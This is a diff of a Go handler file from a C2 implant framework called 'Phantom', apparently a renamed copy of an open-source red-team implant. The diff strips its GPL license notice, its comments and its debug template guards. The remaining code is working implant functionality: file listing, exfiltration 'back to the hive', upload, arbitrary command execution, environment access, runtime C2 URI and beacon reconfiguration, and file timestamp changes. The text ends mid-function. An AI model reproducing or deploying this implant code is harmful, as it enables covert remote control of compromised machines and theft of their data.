@@ -1,22 +1,5 @@
 package handlers
 
-/*
-	Phantom Implant Framework
-	Copyright (C) 2019  Bishop Fox
-
-	This program is free software: you can redistribute it and/or modify
-	it under the terms of the GNU General Public License as published by
-	the Free Software Foundation, either version 3 of the License, or
-	(at your option) any later version.
-
-	This program is distributed in the hope that it will be useful,
-	but WITHOUT ANY WARRANTY; without even the implied warranty of
-	MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
-	GNU General Public License for more details.
-
-	You should have received a copy of the GNU General Public License
-	along with this program.  If not, see <https://www.gnu.org/licenses/>.
-*/
 
 import (
 	"archive/tar"
@@ -37,9 +20,7 @@ import (
 	"time"
 	"unicode/utf8"
 
-	// {{if .Config.Debug}}
 	"log"
-	// {{end}}
 
 	"github.com/cryptdefender3232/phantom/implant/phantom/handlers/matcher"
 	"github.com/cryptdefender3232/phantom/implant/phantom/transports"
@@ -48,80 +29,47 @@ import (
 	"google.golang.org/protobuf/proto"
 )
 
-// RPCResponse - Request/response callback
 type RPCResponse func([]byte, error)
 
-// RPCHandler - Request handler
 type RPCHandler func([]byte, RPCResponse)
 
-// KillHandler - Handlers that need to interact directly with the transport
 type KillHandler func([]byte, *transports.Connection) error
 
-// TunnelHandler - Tunnel related functionality for duplex connections
 type TunnelHandler func(*phantompb.Envelope, *transports.Connection)
 
-// -----------------------------------------------------
-// -----------------------------------------------------
-// -----------------------------------------------------
-// --- PURE GO / PLATFORM INDEPENDENT HANDLERS ONLY  ---
-// -----------------------------------------------------
-// -----------------------------------------------------
-// -----------------------------------------------------
 
 func pingHandler(data []byte, resp RPCResponse) {
 	ping := &phantompb.Ping{}
 	err := proto.Unmarshal(data, ping)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v", err)
-		// {{end}}
 		return
 	}
-	// {{if .Config.Debug}}
 	log.Printf("ping id = %d", ping.Nonce)
-	// {{end}}
 	data, err = proto.Marshal(ping)
 	resp(data, err)
 }
 
 func determineDirPathFilter(targetPath string) (string, string) {
-	// The filter
 	filter := ""
 
-	// The path the filter applies to
 	path := ""
 
-	/*
-		Check to see if the remote path is a filter or contains a filter.
-		If the path passes the test to be a filter, then it is a filter
-		because paths are not valid filters.
-	*/
 	if targetPath != "." {
 
-		// Check if the path contains a filter
-		// Test on a standardized version of the path (change any \ to /)
 		testPath := strings.Replace(targetPath, "\\", "/", -1)
-		/*
-			Cannot use the path or filepath libraries because the OS
-			of the client does not necessarily match the OS of the
-			implant
-		*/
 		lastSeparatorOccurrence := strings.LastIndex(testPath, "/")
 
 		if lastSeparatorOccurrence == -1 {
-			// Then this is only a filter
 			filter = targetPath
 			path = "."
 		} else {
-			// Then we need to test for a filter on the end of the string
 
-			// The indices should be the same because we did not change the length of the string
 			path = targetPath[:lastSeparatorOccurrence+1]
 			filter = targetPath[lastSeparatorOccurrence+1:]
 		}
 	} else {
 		path = targetPath
-		// filter remains blank
 	}
 
 	return path, filter
@@ -140,13 +88,10 @@ func dirListHandler(data []byte, resp RPCResponse) {
 	dirListReq := &phantompb.LsReq{}
 	err := proto.Unmarshal(data, dirListReq)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v", err)
-		// {{end}}
 		return
 	}
 
-	// Handle the case where a directory is provided without a trailing separator
 	var targetPath string
 
 	if pathIsDirectory(dirListReq.Path) {
@@ -159,7 +104,6 @@ func dirListHandler(data []byte, resp RPCResponse) {
 
 	dir, rootDirEntry, files, err := getDirList(path)
 
-	// Convert directory listing to protobuf
 	timezone, offset := time.Now().Zone()
 	dirList := &phantompb.Ls{Path: dir, Timezone: timezone, TimezoneOffset: int32(offset)}
 	if err == nil {
@@ -174,9 +118,8 @@ func dirListHandler(data []byte, resp RPCResponse) {
 		rootDirInfo, err = rootDirEntry.Info()
 	}
 	if err == nil && rootDirInfo != nil && filter == "" {
-		// We should not get an error because we created the DirEntry object from the FileInfo object
 		dirList.Files = append(dirList.Files, &phantompb.FileInfo{
-			Name:    ".", // Cannot use the name from the FileInfo / DirEntry because that is the name of the directory
+			Name:    ".",
 			Size:    rootDirInfo.Size(),
 			ModTime: rootDirInfo.ModTime().Unix(),
 			Mode:    rootDirInfo.Mode().String(),
@@ -195,8 +138,6 @@ func dirListHandler(data []byte, resp RPCResponse) {
 		} else {
 			match, err = matcher.Match(filter, dirEntry.Name())
 			if err != nil {
-				// Then this is a bad filter, and it will be a bad filter
-				// on every iteration of the loop, so we might as well break now
 				dirList.Response = &commonpb.Response{Err: err.Error()}
 				break
 			}
@@ -208,13 +149,7 @@ func dirListHandler(data []byte, resp RPCResponse) {
 			if err == nil {
 				phantomFileInfo.Size = fileInfo.Size()
 				phantomFileInfo.ModTime = fileInfo.ModTime().Unix()
-				/* Send the time back to the client / server as the number of seconds
-				since epoch.  This will decouple formatting the time to display from the
-				time itself.  We can change the format of the time displayed in the client
-				and not have to worry about having to update implants.
-				*/
 				phantomFileInfo.Mode = fileInfo.Mode().String()
-				// Check if this is a symlink, and if so, add the path the link points to
 				if fileInfo.Mode()&os.ModeSymlink == os.ModeSymlink {
 					linkPath, err = filepath.EvalSymlinks(path + dirEntry.Name())
 					if err != nil {
@@ -241,7 +176,6 @@ func dirListHandler(data []byte, resp RPCResponse) {
 		}
 	}
 
-	// Send back the response
 	data, err = proto.Marshal(dirList)
 	resp(data, err)
 }
@@ -249,9 +183,7 @@ func dirListHandler(data []byte, resp RPCResponse) {
 func getDirList(target string) (string, fs.DirEntry, []fs.DirEntry, error) {
 	dir, err := filepath.Abs(target)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("dir list failed to construct path %s", err)
-		// {{end}}
 		return "", nil, nil, err
 	}
 	rootInfo, err := os.Stat(dir)
@@ -261,17 +193,6 @@ func getDirList(target string) (string, fs.DirEntry, []fs.DirEntry, error) {
 		}
 		return dir, nil, []fs.DirEntry{}, err
 	}
-	/*
-		We could place the entry for the directory itself
-		at the beginning of the returned slice of DirEntry
-		objects, but then it is not clear if that is the
-		root directory or a directory / file in the root
-		directory with the same name as the root directory.
-
-		Using WalkDir is not great here because you cannot
-		tell it to not be recursive, so we will be wasting
-		cycles telling it to skip directories and files
-	*/
 	files, err := os.ReadDir(dir)
 	return dir, fs.FileInfoToDirEntry(rootInfo), files, err
 }
@@ -280,9 +201,7 @@ func rmHandler(data []byte, resp RPCResponse) {
 	rmReq := &phantompb.RmReq{}
 	err := proto.Unmarshal(data, rmReq)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %s", err)
-		// {{end}}
 		return
 	}
 
@@ -321,9 +240,7 @@ func mvHandler(data []byte, resp RPCResponse) {
 	mvReq := &phantompb.MvReq{}
 	err := proto.Unmarshal(data, mvReq)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v", err)
-		// {{end}}
 		return
 	}
 
@@ -343,9 +260,7 @@ func cpHandler(data []byte, resp RPCResponse) {
 	cpReq := &phantompb.CpReq{}
 	err := proto.Unmarshal(data, cpReq)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v", err)
-		// {{end}}
 		return
 	}
 
@@ -356,9 +271,7 @@ func cpHandler(data []byte, resp RPCResponse) {
 
 	srcFile, err := os.Open(cpReq.Src)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("failed to open source file: %v", err)
-		// {{end}}
 
 		copy.Response = &commonpb.Response{Err: err.Error()}
 		data, err = proto.Marshal(copy)
@@ -369,9 +282,7 @@ func cpHandler(data []byte, resp RPCResponse) {
 
 	dstFile, err := os.Create(cpReq.Dst)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("failed to open destination file: %v", err)
-		// {{end}}
 
 		copy.Response = &commonpb.Response{Err: err.Error()}
 		data, err = proto.Marshal(copy)
@@ -382,9 +293,7 @@ func cpHandler(data []byte, resp RPCResponse) {
 
 	bytesWritten, err := io.Copy(dstFile, srcFile)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("failed to copy bytes to destination file: %v", err)
-		// {{end}}
 
 		copy.Response = &commonpb.Response{Err: err.Error()}
 		data, err = proto.Marshal(copy)
@@ -394,9 +303,7 @@ func cpHandler(data []byte, resp RPCResponse) {
 
 	err = dstFile.Sync()
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("failed to sync destination file: %v", err)
-		// {{end}}
 
 		copy.Response = &commonpb.Response{Err: err.Error()}
 		data, err = proto.Marshal(copy)
@@ -413,9 +320,7 @@ func mkdirHandler(data []byte, resp RPCResponse) {
 	mkdirReq := &phantompb.MkdirReq{}
 	err := proto.Unmarshal(data, mkdirReq)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v", err)
-		// {{end}}
 		return
 	}
 
@@ -437,9 +342,7 @@ func cdHandler(data []byte, resp RPCResponse) {
 	cdReq := &phantompb.CdReq{}
 	err := proto.Unmarshal(data, cdReq)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v", err)
-		// {{end}}
 		resp([]byte{}, err)
 		return
 	}
@@ -452,9 +355,7 @@ func cdHandler(data []byte, resp RPCResponse) {
 		return
 	}
 
-	// {{if .Config.Debug}}
 	log.Printf("cd '%s' -> %s", cdReq.Path, dir)
-	// {{end}}
 
 	data, err = proto.Marshal(pwd)
 	resp(data, err)
@@ -464,9 +365,7 @@ func pwdHandler(data []byte, resp RPCResponse) {
 	pwdReq := &phantompb.PwdReq{}
 	err := proto.Unmarshal(data, pwdReq)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v", err)
-		// {{end}}
 		resp([]byte{}, err)
 		return
 	}
@@ -490,15 +389,7 @@ func readSingleFile(path string, maxBytes, maxLines int64) ([]byte, error) {
 	}
 	defer fileHandle.Close()
 
-	/*
-		Made a bit of a design decision - this function is going to go for accuracy.
-		To that end, if maxLines is specified and those lines are all blank, that is
-		what the user will get back. The other approach would be to skip blank lines
-		but that would not be accurate. So if you head or tail a file that starts or
-		ends with blank lines, you are going to get those blank lines. :)
-	*/
 
-	// If maxBytes is negative, seek to that many bytes from the end of the file
 	if maxBytes < 0 {
 		_, err = fileHandle.Seek(maxBytes, io.SeekEnd)
 		if err != nil {
@@ -511,16 +402,12 @@ func readSingleFile(path string, maxBytes, maxLines int64) ([]byte, error) {
 	var bytesRead int64 = 0
 
 	for {
-		// Read a single line
 		line, err := reader.ReadBytes('\n')
 		if err != nil && err != io.EOF {
-			// We hit an error trying to read the file
 			return nil, err
 		}
 
 		if maxBytes > 0 && bytesRead+int64(len(line)) > maxBytes {
-			// If we save this line, then we will have read too many bytes.
-			// Truncate the line
 			remainingBytes := maxBytes - bytesRead
 			line = line[:remainingBytes]
 		}
@@ -528,23 +415,18 @@ func readSingleFile(path string, maxBytes, maxLines int64) ([]byte, error) {
 		lines = append(lines, string(line))
 		bytesRead += int64(len(line))
 
-		// If this is the end of the file, then we are done reading the file
 		if err == io.EOF {
 			break
 		}
 
-		// If we have read the maximum number of bytes we are allowed to read, we are done reading the file
 		if maxBytes > 0 && bytesRead >= maxBytes {
 			break
 		}
 	}
 
-	// If maxLines is negative, slice the last maxLines * -1 lines
 	if maxLines < 0 {
-		// Determine where in the line buffer we should be for negative lines
 		startIndex := int64(len(lines)) + maxLines
 		if startIndex < 0 {
-			// Make sure we do not go out of bounds
 			startIndex = 0
 		}
 		lines = lines[startIndex:]
@@ -552,7 +434,6 @@ func readSingleFile(path string, maxBytes, maxLines int64) ([]byte, error) {
 		lines = lines[:maxLines]
 	}
 
-	// Join the lines
 	combinedFileData := strings.Join(lines, "")
 	return []byte(combinedFileData), nil
 }
@@ -568,9 +449,7 @@ func readMultipleFiles(path string, filter string, recurse bool) *phantompb.Down
 	}
 
 	readFiles, unreadableFiles, err := compressDir(path, filter, recurse, &downloadData)
-	// {{if .Config.Debug}}
 	log.Printf("error creating the archive: %v", err)
-	// {{end}}
 
 	downloadResponse.ReadFiles = int32(readFiles)
 	downloadResponse.UnreadableFiles = int32(unreadableFiles)
@@ -589,10 +468,8 @@ func readMultipleFiles(path string, filter string, recurse bool) *phantompb.Down
 	return downloadResponse
 }
 
-// func prepareDownload(path string, filter string, recurse bool, maxBytes int64, maxLines int64) ([]byte, bool, int, int, error) {
 func prepareDownload(path string, filter string, recurse bool, restrictedToFiles bool, maxBytes int64, maxLines int64) *phantompb.Download {
 	var err error
-	// Default response
 	var downloadResponse *phantompb.Download = &phantompb.Download{
 		Path:            path + filter,
 		Exists:          false,
@@ -602,10 +479,8 @@ func prepareDownload(path string, filter string, recurse bool, restrictedToFiles
 		Response:        &commonpb.Response{},
 	}
 
-	// Check to see how many files or dirs match path+filter
 	matches, err := filepath.Glob(path + filter)
 	if err != nil {
-		// If we got here, then there is something wrong with the supplied pattern
 		downloadResponse.Response = &commonpb.Response{
 			Err: fmt.Sprintf("%v", err),
 		}
@@ -613,7 +488,6 @@ func prepareDownload(path string, filter string, recurse bool, restrictedToFiles
 	}
 
 	if len(matches) == 0 {
-		// Then nothing matches the pattern and there is nothing to download
 		downloadResponse.Response = &commonpb.Response{
 			Err: "no files match pattern",
 		}
@@ -628,11 +502,8 @@ func prepareDownload(path string, filter string, recurse bool, restrictedToFiles
 		}
 
 		if !fileInfo.IsDir() {
-			// If we are here, the user requested a single file
 			fileData, err := readSingleFile(matches[0], maxBytes, maxLines)
-			//{{if .Config.Debug}}
 			log.Printf("error while preparing download for %s: %v", matches[0], err)
-			//{{end}}
 			if err != nil {
 				downloadResponse.Response = &commonpb.Response{
 					Err: fmt.Sprintf("%v", err),
@@ -661,7 +532,6 @@ func prepareDownload(path string, filter string, recurse bool, restrictedToFiles
 		}
 	}
 
-	// If we are here, then the user wants multiple files (a directory or part of a directory)
 	if restrictedToFiles {
 		downloadResponse.Response = &commonpb.Response{
 			Err: "multiple files match pattern, command is restricted to one file",
@@ -672,16 +542,13 @@ func prepareDownload(path string, filter string, recurse bool, restrictedToFiles
 	return downloadResponse
 }
 
-// Send a file back to the hive
 func downloadHandler(data []byte, resp RPCResponse) {
 	var download *phantompb.Download
 
 	downloadReq := &phantompb.DownloadReq{}
 	err := proto.Unmarshal(data, downloadReq)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v", err)
-		// {{end}}
 		resp([]byte{}, err)
 		return
 	}
@@ -690,14 +557,8 @@ func downloadHandler(data []byte, resp RPCResponse) {
 	if pathIsDirectory(target) {
 		target += string(os.PathSeparator)
 		if downloadReq.RestrictedToFile {
-			/*
-				The user has asked to perform a download operation that should only be allowed on
-				files, and this is a directory. We should let them know.
-			*/
 			err = fmt.Errorf("cannot complete command because target %s is a directory", target)
-			// {{if .Config.Debug}}
 			log.Printf("error completing download command: %v", err)
-			// {{end}}
 			download = &phantompb.Download{Path: target, Exists: false, ReadFiles: 0, UnreadableFiles: 0}
 			download.Response = &commonpb.Response{
 				Err: fmt.Sprintf("%v", err),
@@ -730,7 +591,6 @@ func searchFileForPattern(searchPath string, searchPattern *regexp.Regexp, lines
 	var linePosition int64 = 1
 	var linesBefore []string
 	var linesAfter []string
-	// A slice containing the line numbers that we need to capture lines up to
 	var linePositionsAfter []int64
 	var resultIndex int = 0
 	binaryFile := false
@@ -738,12 +598,9 @@ func searchFileForPattern(searchPath string, searchPattern *regexp.Regexp, lines
 
 	for fileScanner.Scan() {
 		line := fileScanner.Text()
-		// If the line is not valid UTF-8, then the file contains binary
-		// We do not want to send binary data back to the client
 		textLine = utf8.ValidString(line)
 		if !textLine {
 			binaryFile = true
-			// Disable before and after line counts
 			linesBeforeCount = 0
 			linesAfterCount = 0
 		}
@@ -796,7 +653,6 @@ func searchFileForPattern(searchPath string, searchPattern *regexp.Regexp, lines
 		linePosition += 1
 	}
 
-	// We reached the end of the file, but we need to make sure we capture any lines that might be queued up
 	if linesAfterCount > 0 && len(linePositionsAfter) > 0 && !binaryFile {
 		for idx, afterLinePosition := range linePositionsAfter {
 			sliceStopPosition := len(linesAfter)
@@ -827,11 +683,9 @@ func searchPathForPattern(searchPath string, filter string, searchPattern *regex
 	for _, file := range fileList {
 		fi, err := os.Stat(file)
 		if err != nil {
-			// Cannot get info on the file, so skip it
 			continue
 		}
 
-		// If the file is a symlink replace fileInfo and path with the symlink destination.
 		if fi.Mode()&os.ModeSymlink == os.ModeSymlink {
 			file, err = filepath.EvalSymlinks(file)
 			if err != nil {
@@ -839,11 +693,9 @@ func searchPathForPattern(searchPath string, filter string, searchPattern *regex
 			}
 		}
 
-		// Do the grep
 		fileResults, binaryFile, err := searchFileForPattern(file, searchPattern, linesBefore, linesAfter)
 
 		if err != nil {
-			// The error for this file will go back in the results
 			result := &phantompb.GrepResult{LineNumber: -1, Positions: nil, Line: err.Error()}
 			results[file] = &phantompb.GrepResultsForFile{FileResults: []*phantompb.GrepResult{result}, IsBinary: binaryFile}
 			continue
@@ -862,7 +714,6 @@ func performGrep(searchPath string, searchPattern *regexp.Regexp, recursive bool
 
 	fileInfo, err := os.Stat(target)
 	if err == nil && !fileInfo.IsDir() {
-		// Then this is a single file
 		result, binaryFile, err := searchFileForPattern(target, searchPattern, linesBefore, linesAfter)
 		if err != nil {
 			return nil, err
@@ -872,14 +723,9 @@ func performGrep(searchPath string, searchPattern *regexp.Regexp, recursive bool
 		return results, nil
 	} else if err == nil && fileInfo.IsDir() {
 		if fileInfo.IsDir() {
-			// Even if the implant is running on Windows, Go can deal with "/" as a path separator
 			target += "/"
 		}
 	}
-	/*
-		The search path might not exist or be accessible,
-		but we will determine that when we try to do the search
-	*/
 
 	path, filter := determineDirPathFilter(target)
 
@@ -893,22 +739,16 @@ func grepHandler(data []byte, resp RPCResponse) {
 	err := proto.Unmarshal(data, grepReq)
 
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v", err)
-		// {{end}}
 		resp([]byte{}, err)
 		return
 	}
 
 	grep := &phantompb.Grep{Results: nil}
 
-	// Sanity check the request (does the regex compile?)
 	searchRegex, err := regexp.Compile(grepReq.SearchPattern)
 	if err != nil {
-		// There is something wrong with the supplied regex
-		// {{if .Config.Debug}}
 		log.Printf("error getting parsing the search pattern: %v", err)
-		// {{end}}
 		grep.Response = &commonpb.Response{
 			Err: fmt.Sprintf("There was a problem with the supplied search pattern: %v", err),
 		}
@@ -941,25 +781,19 @@ func extractFiles(data []byte, path string, overwrite bool) (int, int, error) {
 		header, err := reader.Next()
 		switch {
 		case err == io.EOF:
-			// Then we are done
 			return filesWritten, filesSkipped, nil
 		case err != nil:
-			// We should return the up to the caller
 			return filesWritten, filesSkipped, err
 		case header == nil:
-			// Just in case the error is nil, skip it
 			continue
 		}
-		// Validate file path
 		fileName := filepath.Join(path, header.Name)
 		if !strings.HasPrefix(fileName, filepath.Clean(path)+string(os.PathSeparator)) {
-			// Invalid path
 			continue
 		}
 
 		_, err = os.Stat(fileName)
 
-		// Take different actions based on whether this header entry is a directory or a file
 		switch header.Typeflag {
 		case tar.TypeDir:
 			if err != nil {
@@ -969,15 +803,12 @@ func extractFiles(data []byte, path string, overwrite bool) (int, int, error) {
 			}
 		case tar.TypeReg:
 			if err == nil {
-				// Then the file exists
 				if !overwrite {
-					// If we are not overwriting files, then skip this entry
 					filesSkipped += 1
 					continue
 				}
 			}
 
-			// Check to make sure the destination directory exists, and if it does not, create it
 			destinationDir := filepath.Dir(fileName)
 			if _, err = os.Stat(destinationDir); errors.Is(err, fs.ErrNotExist) {
 				if err = os.MkdirAll(destinationDir, 0750); err != nil {
@@ -1004,23 +835,18 @@ func uploadHandler(data []byte, resp RPCResponse) {
 	uploadReq := &phantompb.UploadReq{}
 	err := proto.Unmarshal(data, uploadReq)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v", err)
-		// {{end}}
 		resp([]byte{}, err)
 		return
 	}
 
 	uploadPath, err := filepath.Abs(uploadReq.Path)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("upload path error: %v", err)
-		// {{end}}
 		resp([]byte{}, err)
 		return
 	}
 
-	// Process Upload
 	upload := &phantompb.Upload{Path: uploadPath}
 	uploadPathInfo, err := os.Stat(uploadPath)
 	if err != nil {
@@ -1030,7 +856,6 @@ func uploadHandler(data []byte, resp RPCResponse) {
 			}
 		} else if errors.Is(err, fs.ErrNotExist) {
 			if uploadReq.IsDirectory {
-				// We need to make a directory for the files
 				err = os.MkdirAll(uploadPath, 0750)
 				if err != nil && !errors.Is(err, fs.ErrExist) {
 					upload.Response = &commonpb.Response{
@@ -1038,7 +863,6 @@ func uploadHandler(data []byte, resp RPCResponse) {
 					}
 				}
 			} else {
-				// If the file does not exist, that is fine because we will create it.
 				err = nil
 			}
 		}
@@ -1051,24 +875,19 @@ func uploadHandler(data []byte, resp RPCResponse) {
 			uploadPath += uploadReq.FileName
 			uploadPathInfo, err = os.Stat(uploadPath)
 			upload.Path = uploadPath
-			// We will deal with any error in a bit.
 			if err != nil && errors.Is(err, fs.ErrNotExist) {
-				// If the file does not exist, that is fine because we will create it.
 				err = nil
 			}
 		}
 	}
 
 	if uploadPathInfo != nil && !uploadPathInfo.IsDir() && !uploadReq.Overwrite {
-		// Then we are trying to overwrite a file that exists and
-		// the overwrite flag was not specified
 		err = fmt.Errorf("%s exists, but the overwrite flag was not set", uploadPath)
 		upload.Response = &commonpb.Response{
 			Err: fmt.Sprintf("%v", err),
 		}
 	}
 
-	// If we have not resolved the error by now, then bail.
 	if err != nil {
 		data, _ = proto.Marshal(upload)
 		resp(data, err)
@@ -1082,7 +901,6 @@ func uploadHandler(data []byte, resp RPCResponse) {
 	} else {
 		uploadData = uploadReq.Data
 	}
-	// Check for decode errors
 	if err != nil {
 		upload.Response = &commonpb.Response{
 			Err: fmt.Sprintf("%v", err),
@@ -1116,7 +934,6 @@ func uploadHandler(data []byte, resp RPCResponse) {
 				upload.UnwriteableFiles = 1
 				upload.WrittenFiles = 0
 			} else {
-				// Create file, write data to file system
 				f.Write(uploadData)
 				f.Close()
 				upload.WrittenFiles = 1
@@ -1140,9 +957,7 @@ func executeHandler(data []byte, resp RPCResponse) {
 	execReq := &phantompb.ExecuteReq{}
 	err = proto.Unmarshal(data, execReq)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v", err)
-		// {{end}}
 		return
 	}
 
@@ -1217,11 +1032,8 @@ func executeHandler(data []byte, resp RPCResponse) {
 		cmd.Stdout = stdOut
 		cmd.Stderr = stdErr
 		err := cmd.Run()
-		//{{if .Config.Debug}}
 		log.Printf("Exec (%v): %s", err, string(stdOutBuff.String()))
-		//{{end}}
 		if err != nil {
-			// Exit errors are not a failure of the RPC, but of the command.
 			if exiterr, ok := err.(*exec.ExitError); ok {
 				execResp.Status = uint32(exiterr.ExitCode())
 			} else {
@@ -1260,9 +1072,7 @@ func getEnvHandler(data []byte, resp RPCResponse) {
 	envReq := &phantompb.EnvReq{}
 	err := proto.Unmarshal(data, envReq)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v\n", err)
-		// {{end}}
 		return
 	}
 	variables := os.Environ()
@@ -1293,9 +1103,7 @@ func setEnvHandler(data []byte, resp RPCResponse) {
 	envReq := &phantompb.SetEnvReq{}
 	err := proto.Unmarshal(data, envReq)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v\n", err)
-		// {{end}}
 		return
 	}
 
@@ -1314,9 +1122,7 @@ func unsetEnvHandler(data []byte, resp RPCResponse) {
 	unsetEnvReq := &phantompb.UnsetEnvReq{}
 	err := proto.Unmarshal(data, unsetEnvReq)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v\n", err)
-		// {{end}}
 		return
 	}
 
@@ -1335,16 +1141,13 @@ func reconfigureHandler(data []byte, resp RPCResponse) {
 	reconfigReq := &phantompb.ReconfigureReq{}
 	err := proto.Unmarshal(data, reconfigReq)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v\n", err)
-		// {{end}}
 		return
 	}
 	if reconfigReq.ReconnectInterval != 0 {
 		transports.SetReconnectInterval(reconfigReq.ReconnectInterval)
 	}
 
-	// {{if .Config.IsBeacon}}
 	if reconfigReq.BeaconInterval != 0 {
 		transports.SetInterval(reconfigReq.BeaconInterval)
 	}
@@ -1352,19 +1155,15 @@ func reconfigureHandler(data []byte, resp RPCResponse) {
 		transports.SetJitter(reconfigReq.BeaconJitter)
 	}
 	if reconfigReq.C2URI != "" {
-		// {{if .Config.Debug}}
 		log.Printf("[*] Received new C2 URI: %s", reconfigReq.C2URI)
-		// {{end}}
 		transports.SetC2URI(reconfigReq.C2URI)
 	}
-	// {{end}}
 
 	reconfigResp := &phantompb.Reconfigure{}
 	data, err = proto.Marshal(reconfigResp)
 	resp(data, err)
 }
 
-// ---------------- Data Encoders ----------------
 
 func gzipWrite(w io.Writer, data []byte) error {
 	gw, err := gzip.NewWriterLevel(w, gzip.BestSpeed)
@@ -1377,7 +1176,6 @@ func gzipWrite(w io.Writer, data []byte) error {
 }
 
 func gzipRead(data []byte) ([]byte, error) {
-	//bytes.NewReader(data)
 	reader, err := gzip.NewReader(bytes.NewReader(data))
 	if err != nil {
 		return nil, err
@@ -1391,26 +1189,13 @@ func gzipRead(data []byte) ([]byte, error) {
 }
 
 func standarizeArchiveFileName(path string) string {
-	// Change all backslashes to forward slashes
 	var standardFilePath string = strings.ReplaceAll(path, "\\", "/")
 
-	/*
-		Remove the volume / root from the directory
-		path. This makes it so that files on the
-		system where the archive is extracted to
-		will not be clobbered.
-
-		Tried with filepath.VolumeName, but that function
-		does not work reliably with Windows paths
-	*/
 	if strings.HasPrefix(standardFilePath, "//") {
-		// If this a UNC path, filepath.Rel is not going to work
 		return standardFilePath[2:]
 	} else {
-		// Calculate a path relative to the root
 		pathParts := strings.SplitN(standardFilePath, "/", 2)
 		if len(pathParts) < 2 {
-			// Then something is wrong with this path
 			return standardFilePath
 		}
 
@@ -1418,16 +1203,8 @@ func standarizeArchiveFileName(path string) string {
 		fileRelPath := pathParts[1]
 
 		if basePath == "" {
-			// If base path is blank, that means it started with / and / is the root
 			return fileRelPath
 		} else {
-			/*
-				Then this is almost certainly Windows, and we will set the archive up
-				so that it preserves the path but without the colon.
-				Something like:
-				c/windows/system32/file.whatever
-				Colons are not legal in Windows filenames, so let's get rid of them.
-			*/
 			basePath = strings.ReplaceAll(basePath, ":", "")
 			basePath = strings.ToLower(basePath)
 			return basePath + "/" + fileRelPath
@@ -1437,15 +1214,6 @@ func standarizeArchiveFileName(path string) string {
 
 func buildFileList(path string, filter string, recurse bool) ([]string, error) {
 	var matchingFiles []string
-	/*
-		Build the list of files to include in the archive or to search.
-
-		Walking the directory can take a long time and do a lot of unnecessary work
-		if we do not need to recurse through subdirectories.
-
-		If we are not recursing, then read the directory without worrying about
-		subdirectories.
-	*/
 	if !recurse {
 		testPath := strings.ReplaceAll(path, "\\", "/")
 		directory, err := os.Open(path)
@@ -1473,11 +1241,9 @@ func buildFileList(path string, filter string, recurse bool) ([]string, error) {
 		filepath.WalkDir(path, func(file string, d os.DirEntry, err error) error {
 			filePath := strings.ReplaceAll(file, "\\", "/")
 			if filter != "" {
-				// Normalize paths
 				testPath := strings.ReplaceAll(filepath.Dir(file), "\\", "/") + "/"
 				match, matchErr := matcher.Match(testPath+filter, filePath)
 				if !match || matchErr != nil {
-					// If there is an error, it is because the filter is bad, so it is not a match
 					return nil
 				}
 				matchingFiles = append(matchingFiles, file)
@@ -1498,14 +1264,6 @@ func compressDir(path string, filter string, recurse bool, buf io.Writer) (int, 
 	unreadableFiles := 0
 	var matchingFiles []string
 
-	/*
-		There is an edge case where if you are trying to download a junction on Windows,
-		you will get access denied
-
-		To resolve this, we will resolve the junction or symlink before we do anything.
-		Even though resolving the symlink first is not necessary on *nix, it does not hurt
-		and will make it so that we do not have to detect if we are on Windows.
-	*/
 	pathInfo, err := os.Lstat(path)
 	if err != nil {
 		return readFiles, unreadableFiles, err
@@ -1516,8 +1274,6 @@ func compressDir(path string, filter string, recurse bool, buf io.Writer) (int, 
 		if err != nil {
 			return readFiles, unreadableFiles, err
 		}
-		// The path we get back from EvalSymlinks does not have a trailing separator
-		// Forward slash is fine even on Windows.
 		path += "/"
 	}
 
@@ -1529,14 +1285,12 @@ func compressDir(path string, filter string, recurse bool, buf io.Writer) (int, 
 	for _, file := range matchingFiles {
 		fi, err := os.Stat(file)
 		if err != nil {
-			// Cannot get info on the file, so skip it
 			unreadableFiles += 1
 			continue
 		}
 
 		fileName := standarizeArchiveFileName(file)
 
-		// If the file is a SymLink replace fileInfo and path with the symlink destination.
 		if fi.Mode()&os.ModeSymlink == os.ModeSymlink {
 			file, err = filepath.EvalSymlinks(file)
 			if err != nil {
@@ -1556,13 +1310,10 @@ func compressDir(path string, filter string, recurse bool, buf io.Writer) (int, 
 			unreadableFiles += 1
 			continue
 		}
-		// Keep the symlink file path for the header name.
 		header.Name = filepath.ToSlash(fileName)
-		// Check that we can open the file before we try to write it to the archive
 		if !fi.IsDir() {
 			data, err := os.Open(file)
 			if err != nil {
-				// Skip this file and do not write it to the archive.
 				unreadableFiles += 1
 				continue
 			}
@@ -1609,16 +1360,13 @@ func chtimesHandler(data []byte, resp RPCResponse) {
 	chtimesReq := &phantompb.ChtimesReq{}
 	err := proto.Unmarshal(data, chtimesReq)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v", err)
-		// {{end}}
 		return
 	}
 
 	chtimes := &phantompb.Chtimes{}
 	target, _ := filepath.Abs(chtimesReq.Path)
 	chtimes.Path = target
-	// Make sure file exists
 	_, err = os.Stat(target)
 
